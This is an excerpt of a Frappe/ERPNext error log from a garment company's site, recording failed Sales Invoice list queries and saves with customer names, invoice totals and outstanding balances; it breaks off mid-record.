+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","DEEPAK"],["Sales Invoice","status","=","Draft"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-09 09:18:06,624 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'filters': '[["Sales Invoice","customer","=","DEEPAK"],["Sales Invoice","status","=","Draft"]]', 'fields': '[]', 'distinct': 'false', 'limit': '1001', 'cmd': 'frappe.desk.reportview.get_count'}
+2026-04-09 09:32:01,671 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 09:32:01,675 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 09:32:01,678 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 10:40:59,543 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'txt': 'RAJESH BHAI', 'doctype': 'Customer', 'reference_doctype': 'Sales Invoice', 'page_length': '10', 'link_fieldname': 'customer', 'docname': 'RAJESH BHAI', 'fields_to_fetch': '[]', 'cmd': 'frappe.client.validate_link_and_fetch'}
+2026-04-09 10:40:59,544 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'docname': 'RAJESH BHAI-02930', 'cmd': 'erpnext.accounts.doctype.unreconcile_payment.unreconcile_payment.doc_has_references'}
+2026-04-09 10:41:00,040 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","RAJESH BHAI"],["Sales Invoice","status","=","Draft"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-09 10:41:00,112 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'filters': '[["Sales Invoice","customer","=","RAJESH BHAI"],["Sales Invoice","status","=","Draft"]]', 'fields': '[]', 'distinct': 'false', 'limit': '1001', 'cmd': 'frappe.desk.reportview.get_count'}
+2026-04-09 10:41:01,549 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'filters': '[["Sales Invoice","customer","=","RAJESH BHAI"],["Sales Invoice","status","=","Draft"]]', 'fields': '[]', 'distinct': 'false', 'limit': '1001', 'cmd': 'frappe.desk.reportview.get_count'}
+2026-04-09 10:47:31,329 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 10:47:31,336 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 10:47:31,340 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 10:47:31,344 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 10:47:31,347 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 11:22:54,367 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doc': '{"name":"ASHIRWAD TRADERS-00010","owner":"karthika@bggarments.in","creation":"2026-04-06 15:51:26.474867","modified":"2026-04-06 15:51:26.474867","modified_by":"karthika@bggarments.in","docstatus":0,"idx":0,"naming_series":"ASHIRWAD TRADERS-.#####","custom_change_invoice_no":0,"custom_new_invoice_no":"00001","customer":"ASHIRWAD TRADERS","custom_alternative_customer_name":"ASHIRWAD","custom_brand":"CRAZY","customer_name":"ASHIRWAD TRADERS","company":"BG GARMENTS NON","custom_lr_reference_no":"31.03.2026-ATC-2050000851*2","custom_location":"JALGAON","posting_date":"2026-04-09","posting_time":"15:51:26.546156","set_posting_time":0,"due_date":"2026-04-06","custom_customer_outstanding_balance":"₹ 79,500.00","custom_customer_base_outstanding":79500,"custom_previous_bill_no":"ASHIRWAD TRADERS-00009","is_pos":0,"is_consolidated":0,"is_return":0,"update_outstanding_for_self":1,"update_billed_amount_in_sales_order":0,"update_billed_amount_in_delivery_note":1,"is_debit_note":0,"apply_tds":0,"is_created_using_pos":0,"has_subcontracted":0,"custom_is_payment_invoice":0,"custom_customer_outstanding_amount":"79500","custom_paid_outstanding_amount":"79500","custom_paid_old_balance_amount":0,"currency":"INR","conversion_rate":1,"selling_price_list":"Standard Selling","price_list_currency":"INR","plc_conversion_rate":1,"ignore_pricing_rule":0,"last_scanned_warehouse":null,"update_stock":0,"custom_total_payment_reference":0,"total_qty":1334,"total_net_weight":0,"base_total":98836,"base_net_total":98836,"total":98836,"net_total":98836,"tax_category":"","base_total_taxes_and_charges":0,"total_taxes_and_charges":0,"base_grand_total":98836,"base_rounding_adjustment":0,"base_rounded_total":98836,"base_in_words":"","grand_total":98836,"rounding_adjustment":0,"use_company_roundoff_cost_center":0,"rounded_total":98836,"in_words":"","total_advance":0,"outstanding_amount":98836,"disable_rounded_total":0,"ignore_tax_withholding_threshold":0,"override_tax_withholding_entries":0,"custom_total_amount_with_outstanding_balance":"178336","apply_discount_on":"Grand Total","base_discount_amount":0,"is_cash_or_non_trade_discount":0,"additional_discount_percentage":0,"discount_amount":0,"total_billing_hours":0,"total_billing_amount":0,"base_paid_amount":0,"paid_amount":0,"base_change_amount":0,"change_amount":0,"allocate_advances_automatically":0,"only_include_allocated_payments":0,"write_off_amount":0,"base_write_off_amount":0,"write_off_outstanding_amount_automatically":0,"redeem_loyalty_points":0,"loyalty_points":0,"loyalty_amount":0,"dont_create_loyalty_points":0,"ignore_default_payment_terms_template":0,"po_no":"","debit_to":"Debtors - BGN","party_account_currency":"INR","is_opening":"No","against_income_account":"Sales - BGN","amount_eligible_for_commission":98836,"commission_rate":0,"total_commission":0,"group_same_items":0,"language":"en","status":"Draft","is_internal_customer":0,"is_discounted":0,"doctype":"Sales Invoice","items":[{"name":"ms1vdkone9","owner":"karthika@bggarments.in","creation":"2026-04-06 15:51:26.474867","modified":"2026-04-06 15:51:26.474867","modified_by":"karthika@bggarments.in","docstatus":0,"idx":1,"has_item_scanned":0,"item_code":"CRAZY JUNIOR BOYS COTTON PRINTED H/S TOP WITH CAPRI SAME SET BG-152 O.NO-10065","custom_remarks":"SIZE-1,2,3,4,5,","item_name":"CRAZY JUNIOR BOYS COTTON PRINTED H/S TOP WITH CAPRI SAME SET BG-152 O.NO-10065","description":"","item_group":"Products","image":"","qty":660,"stock_uom":"Nos","uom":"Nos","conversion_factor":1,"stock_qty":660,"price_list_rate":73,"base_price_list_rate":73,"margin_type":"","margin_rate_or_amount":0,"rate_with_margin":0,"discount_percentage":0,"discount_amount":0,"distributed_discount_amount":0,"base_rate_with_margin":0,"rate":73,"amount":48180,"base_rate":73,"base_amount":48180,"stock_uom_rate":73,"is_free_item":0,"apply_tds":1,"grant_commission":1,"net_rate":73,"net_amount":48180,"base_net_rate":73,"base_net_amount":48180,"delivered_by_supplier":0,"income_account":"Sales - BGN","is_fixed_asset":0,"expense_account":"Cost of Goods Sold - BGN","enable_deferred_revenue":0,"weight_per_unit":0,"total_weight":0,"warehouse":"Stores - BGN","use_serial_batch_fields":0,"allow_zero_valuation_rate":0,"incoming_rate":0,"item_tax_rate":"{}","actual_batch_qty":0,"actual_qty":0,"company_total_stock":0,"delivered_qty":0,"cost_center":"Main - BGN","page_break":0,"parent":"ASHIRWAD TRADERS-00010","parentfield":"items","parenttype":"Sales Invoice","doctype":"Sales Invoice Item"},{"name":"ms1qom1ljl","owner":"karthika@bggarments.in","creation":"2026-04-06 15:51:26.474867","modified":"2026-04-06 15:51:26.474867","modified_by":"karthika@bggarments.in","docstatus":0,"idx":2,"has_item_scanned":0,"item_code":"CRAZY JUNIOR BOYS COTTON PRINTED H/S TOP WITH CAPRI SAME SET BG-152 O.NO-10065","custom_remarks":"SIZE 1,2,3,4,5","item_name":"CRAZY JUNIOR BOYS COTTON PRINTED H/S TOP WITH CAPRI SAME SET BG-152 O.NO-10065","description":"","item_group":"Products","image":"","qty":672,"stock_uom":"Nos","uom":"Set","conversion_factor":1,"stock_qty":672,"price_list_rate":73,"base_price_list_rate":73,"margin_type":"","margin_rate_or_amount":0,"rate_with_margin":0,"discount_percentage":0,"discount_amount":0,"distributed_discount_amount":0,"base_rate_with_margin":0,"rate":73,"amount":49056,"base_rate":73,"base_amount":49056,"stock_uom_rate":73,"is_free_item":0,"apply_tds":1,"grant_commission":1,"net_rate":73,"net_amount":49056,"base_net_rate":73,"base_net_amount":49056,"delivered_by_supplier":0,"income_account":"Sales - BGN","is_fixed_asset":0,"expense_account":"Cost of Goods Sold - BGN","enable_deferred_revenue":0,"weight_per_unit":0,"total_weight":0,"warehouse":"Stores - BGN","use_serial_batch_fields":1,"allow_zero_valuation_rate":0,"incoming_rate":0,"item_tax_rate":"{}","actual_batch_qty":0,"actual_qty":0,"company_total_stock":0,"delivered_qty":0,"cost_center":"Main - BGN","page_break":0,"parent":"ASHIRWAD TRADERS-00010","parentfield":"items","parenttype":"Sales Invoice","doctype":"Sales Invoice Item"},{"name":"ms13oegned","owner":"karthika@bggarments.in","creation":"2026-04-06 15:51:26.474867","modified":"2026-04-06 15:51:26.474867","modified_by":"karthika@bggarments.in","docstatus":0,"idx":3,"has_item_scanned":0,"item_code":"BUNDLE CHARGES","item_name":"BUNDLE CHARGES","description":"BUNDLE CHARGES","item_group":"Services","image":"","qty":2,"stock_uom":"Nos","uom":"Nos","conversion_factor":1,"stock_qty":2,"price_list_rate":750,"base_price_list_rate":750,"margin_type":"Amount","margin_rate_or_amount":50,"rate_with_margin":0,"discount_percentage":0,"discount_amount":-50,"distributed_discount_amount":0,"base_rate_with_margin":0,"rate":800,"amount":1600,"base_rate":800,"base_amount":1600,"stock_uom_rate":800,"is_free_item":0,"apply_tds":1,"grant_commission":1,"net_rate":800,"net_amount":1600,"base_net_rate":800,"base_net_amount":1600,"delivered_by_supplier":0,"income_account":"Sales - BGN","is_fixed_asset":0,"expense_account":"Cost of Goods Sold - BGN","enable_deferred_revenue":0,"weight_per_unit":0,"total_weight":0,"warehouse":"Stores - BGN","use_serial_batch_fields":1,"allow_zero_valuation_rate":0,"incoming_rate":0,"item_tax_rate":"{}","actual_batch_qty":0,"actual_qty":0,"company_total_stock":0,"delivered_qty":0,"cost_center":"Main - BGN","page_break":0,"parent":"ASHIRWAD TRADERS-00010","parentfield":"items","parenttype":"Sales Invoice","doctype":"Sales Invoice Item"}],"taxes":[],"tax_withholding_entries":[],"item_wise_tax_details":[],"pricing_rules":[],"packed_items":[],"timesheets":[],"payments":[],"advances":[],"payment_schedule":[{"name":"ms48om0tfh","owner":"karthika@bggarments.in","creation":"2026-04-06 15:51:26.810661","modified":"2026-04-06 15:51:26.810661","modified_by":"karthika@bggarments.in","docstatus":0,"idx":1,"due_date":"2026-04-06","invoice_portion":100,"credit_days":0,"credit_months":0,"discount":0,"discount_validity":0,"payment_amount":98836,"outstanding":98836,"paid_amount":0,"discounted_amount":0,"base_payment_amount":98836,"base_outstanding":98836,"base_paid_amount":0,"parent":"ASHIRWAD TRADERS-00010","parentfield":"payment_schedule","parenttype":"Sales Invoice","doctype":"Payment Schedule"}],"sales_team":[],"custom_payment_reference":[],"__onload":{"make_payment_via_journal_entry":0,"apply_tds":null},"__last_sync_on":"2026-04-09T11:22:51.081Z","__unsaved":1}', 'action': 'Save', 'cmd': 'frappe.desk.form.save.savedocs'}
+2026-04-09 11:23:53,932 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doc': '{"name":"ASHIRWAD TRADERS-00011","owner":"karthika@bggarments.in","creation":"2026-04-06 15:52:20.184260","modified":"2026-04-06 15:52:20.184260","modified_by":"karthika@bggarments.in","docstatus":0,"idx":0,"naming_series":"ASHIRWAD TRADERS-.#####","custom_change_invoice_no":0,"custom_new_invoice_no":"00001","customer":"ASHIRWAD TRADERS","custom_alternative_customer_name":"ASHIRWAD","custom_brand":"CRAZY","customer_name":"ASHIRWAD TRADERS","company":"BG GARMENTS NON","custom_lr_reference_no":"31.03.2026-ATC-2050000850*2","custom_location":"JALGAON","posting_date":"2026-04-09","posting_time":"15:52:20.228223","set_posting_time":0,"due_date":"2026-04-06","custom_customer_outstanding_balance":"₹ 2,20,960.00","custom_customer_base_outstanding":220960,"custom_previous_bill_no":"ASHIRWAD TRADERS-00009","is_pos":0,"is_consolidated":0,"is_return":0,"update_outstanding_for_self":1,"update_billed_amount_in_sales_order":0,"update_billed_amount_in_delivery_note":1,"is_debit_note":0,"apply_tds":0,"is_created_using_pos":0,"has_subcontracted":0,"custom_is_payment_invoice":0,"custom_customer_outstanding_amount":"79500","custom_paid_outstanding_amount":"79500","custom_paid_old_balance_amount":0,"currency":"INR","conversion_rate":1,"selling_price_list":"Standard Selling","price_list_currency":"INR","plc_conversion_rate":1,"ignore_pricing_rule":0,"last_scanned_warehouse":null,"update_stock":0,"custom_total_payment_reference":0,"total_qty":1322,"total_net_weight":0,"base_total":101920,"base_net_total":101920,"total":101920,"net_total":101920,"tax_category":"","base_total_taxes_and_charges":0,"total_taxes_and_charges":0,"base_grand_total":101920,"base_rounding_adjustment":0,"base_rounded_total":101920,"base_in_words":"","grand_total":101920,"rounding_adjustment":0,"use_company_roundoff_cost_center":0,"rounded_total":101920,"in_words":"","total_advance":0,"outstanding_amount":101920,"disable_rounded_total":0,"ignore_tax_withholding_threshold":0,"override_tax_withholding_entries":0,"custom_total_amount_with_outstanding_balance":"181420","apply_discount_on":"Grand Total","base_discount_amount":0,"is_cash_or_non_trade_discount":0,"additional_discount_percentage":0,"discount_amount":0,"total_billing_hours":0,"total_billing_amount":0,"base_paid_amount":0,"paid_amount":0,"base_change_amount":0,"change_amount":0,"allocate_advances_automatically":0,"only_include_allocated_payments":0,"write_off_amount":0,"base_write_off_amount":0,"write_off_outstanding_amount_automatically":0,"redeem_loyalty_points":0,"loyalty_points":0,"loyalty_amount":0,"dont_create_loyalty_points":0,"ignore_default_payment_terms_template":0,"po_no":"","debit_to":"Debtors - BGN","party_account_currency":"INR","is_opening":"No","against_income_account":"Sales - BGN","amount_eligible_for_commission":101920,"commission_rate":0,"total_commission":0,"group_same_items":0,"language":"en","status":"Draft","is_internal_customer":0,"is_discounted":0,"doctype":"Sales Invoice","items":[{"name":"ncqn4c698v","owner":"karthika@bggarments.in","creation":"2026-04-06 15:52:20.184260","modified":"2026-04-06 15:52:20.184260","modified_by":"karthika@bggarments.in","docstatus":0,"idx":1,"has_item_scanned":0,"item_code":"CRAZY JUNIOR COTTON PRINT H/S TOP WITH PRINTED SHORTS BG-126 O.NO-1667","custom_remarks":"IZE 1,2,3,4,5","item_name":"CRAZY JUNIOR COTTON PRINT H/S TOP WITH PRINTED SHORTS BG-126 O.NO-1667","description":"","item_group":"Products","image":"","qty":1320,"stock_uom":"Nos","uom":"Nos","conversion_factor":1,"stock_qty":1320,"price_list_rate":76,"base_price_list_rate":76,"margin_type":"","margin_rate_or_amount":0,"rate_with_margin":0,"discount_percentage":0,"discount_amount":0,"distributed_discount_amount":0,"base_rate_with_margin":0,"rate":76,"amount":100320,"base_rate":76,"base_amount":100320,"stock_uom_rate":76,"is_free_item":0,"apply_tds":1,"grant_commission":1,"net_rate":76,"net_amount":100320,"base_net_rate":76,"base_net_amount":100320,"delivered_by_supplier":0,"income_account":"Sales - BGN","is_fixed_asset":0,"expense_account":"Cost of Goods Sold - BGN","enable_deferred_revenue":0,"weight_per_unit":0,"total_weight":0,"warehouse":"Stores - BGN","use_serial_batch_fields":0,"allow_zero_valuation_rate":0,"incoming_rate":0,"item_tax_rate":"{}","actual_batch_qty":0,"actual_qty":0,"company_total_stock":0,"delivered_qty":0,"cost_center":"Main - BGN","page_break":0,"parent":"ASHIRWAD TRADERS-00011","parentfield":"items","parenttype":"Sales Invoice","doctype":"Sales Invoice Item"},{"name":"ncqaamsr40","owner":"karthika@bggarments.in","creation":"2026-04-06 15:52:20.184260","modified":"2026-04-06 15:52:20.184260","modified_by":"karthika@bggarments.in","docstatus":0,"idx":2,"has_item_scanned":0,"item_code":"BUNDLE CHARGES","item_name":"BUNDLE CHARGES","description":"BUNDLE CHARGES","item_group":"Services","image":"","qty":2,"stock_uom":"Nos","uom":"Nos","conversion_factor":1,"stock_qty":2,"price_list_rate":750,"base_price_list_rate":750,"margin_type":"Amount","margin_rate_or_amount":50,"rate_with_margin":0,"discount_percentage":0,"discount_amount":-50,"distributed_discount_amount":0,"base_rate_with_margin":0,"rate":800,"amount":1600,"base_rate":800,"base_amount":1600,"stock_uom_rate":800,"is_free_item":0,"apply_tds":1,"grant_commission":1,"net_rate":800,"net_amount":1600,"base_net_rate":800,"base_net_amount":1600,"delivered_by_supplier":0,"income_account":"Sales - BGN","is_fixed_asset":0,"expense_account":"Cost of Goods Sold - BGN","enable_deferred_revenue":0,"weight_per_unit":0,"total_weight":0,"warehouse":"Stores - BGN","use_serial_batch_fields":1,"allow_zero_valuation_rate":0,"incoming_rate":0,"item_tax_rate":"{}","actual_batch_qty":0,"actual_qty":0,"company_total_stock":0,"delivered_qty":0,"cost_center":"Main - BGN","page_break":0,"parent":"ASHIRWAD TRADERS-00011","parentfield":"items","parenttype":"Sales Invoice","doctype":"Sales Invoice Item"}],"taxes":[],"tax_withholding_entries":[],"item_wise_tax_details":[],"pricing_rules":[],"packed_items":[],"timesheets":[],"payments":[],"advances":[],"payment_schedule":[{"name":"ncrh85642b","owner":"karthika@bggarments.in","creation":"2026-04-06 15:52:20.391983","modified":"2026-04-06 15:52:20.391983","modified_by":"karthika@bggarments.in","docstatus":0,"idx":1,"due_date":"2026-04-06","invoice_portion":100,"credit_days":0,"credit_months":0,"discount":0,"discount_validity":0,"payment_amount":101920,"outstanding":101920,"paid_amount":0,"discounted_amount":0,"base_payment_amount":101920,"base_outstanding":101920,"base_paid_amount":0,"parent":"ASHIRWAD TRADERS-00011","parentfield":"payment_schedule","parenttype":"Sales Invoice","doctype":"Payment Schedule"}],"sales_team":[],"custom_payment_reference":[],"__onload":{"make_payment_via_journal_entry":0,"apply_tds":null},"__last_sync_on":"2026-04-09T11:23:51.313Z","__unsaved":1}', 'action': 'Save', 'cmd': 'frappe.desk.form.save.savedocs'}
+2026-04-09 12:47:11,512 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","SAINATH"],["Sales Invoice","status","=","Draft"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-09 12:47:11,675 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'docname': 'SAINATH-01810', 'cmd': 'erpnext.accounts.doctype.unreconcile_payment.unreconcile_payment.doc_has_references'}
+2026-04-09 12:47:12,425 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'filters': '[["Sales Invoice","customer","=","SAINATH"],["Sales Invoice","status","=","Draft"]]', 'fields': '[]', 'distinct': 'false', 'limit': '1001', 'cmd': 'frappe.desk.reportview.get_count'}
+2026-04-09 12:48:01,915 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 12:48:01,920 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 12:48:01,923 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-10 06:29:13,894 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'page': '{"name":"Account Manager","title":"Account Manager","public":1}', 'cmd': 'frappe.desk.desktop.get_desktop_page'}
+2026-04-10 06:32:02,141 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-10 07:23:14,275 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'docname': 'RAMJI TRADERS-AGRA-00098', 'cmd': 'erpnext.accounts.doctype.unreconcile_payment.unreconcile_payment.doc_has_references'}
+2026-04-10 07:23:14,456 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","RAMJI TRADERS-AGRA"],["Sales Invoice","status","=","Draft"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-10 07:23:14,509 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'txt': 'RAMJI TRADERS-AGRA', 'doctype': 'Customer', 'reference_doctype': 'Sales Invoice', 'page_length': '10', 'link_fieldname': 'customer', 'docname': 'RAMJI TRADERS-AGRA', 'fields_to_fetch': '[]', 'cmd': 'frappe.client.validate_link_and_fetch'}
+2026-04-10 07:23:14,691 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'page': '{"name":"Account Manager","title":"Account Manager","public":1}', 'cmd': 'frappe.desk.desktop.get_desktop_page'}
+2026-04-10 07:23:14,862 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'filters': '[["Sales Invoice","customer","=","RAMJI TRADERS-AGRA"],["Sales Invoice","status","=","Draft"]]', 'fields': '[]', 'distinct': 'false', 'limit': '1001', 'cmd': 'frappe.desk.reportview.get_count'}
+2026-04-10 07:31:58,459 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doc': '{"name":"ROYAL AGENCY-GWALIOR-00099","owner":"karthika@bggarments.in","creation":"2026-04-09 14:53:54.792165","modified":"2026-04-09 14:53:54.792165","modified_by":"karthika@bggarments.in","docstatus":0,"idx":0,"naming_series":"ROYAL AGENCY-GWALIOR-.#####","custom_change_invoice_no":0,"custom_new_invoice_no":"00001","customer":"ROYAL AGENCY-GWALIOR","custom_alternative_customer_name":"DILIP KUMAR","custom_brand":"CRAZY","customer_name":"ROYAL AGENCY-GWALIOR","company":"BG GARMENTS NON","custom_lr_reference_no":"02.04.2026-AITC-53374*1","custom_location":"BINA","posting_date":"2026-04-10","posting_time":"14:53:54.881146","set_posting_time":0,"due_date":"2026-04-09","custom_customer_outstanding_balance":"₹ 28,03,282.00","custom_customer_base_outstanding":2803282,"custom_previous_bill_no":"ROYAL AGENCY-GWALIOR-00098","is_pos":0,"is_consolidated":0,"is_return":0,"update_outstanding_for_self":1,"update_billed_amount_in_sales_order":0,"update_billed_amount_in_delivery_note":1,"is_debit_note":0,"apply_tds":0,"is_created_using_pos":0,"has_subcontracted":0,"custom_is_payment_invoice":0,"custom_customer_outstanding_amount":"2803282","custom_paid_outstanding_amount":"2803282","custom_paid_old_balance_amount":0,"currency":"INR","conversion_rate":1,"selling_price_list":"Standard 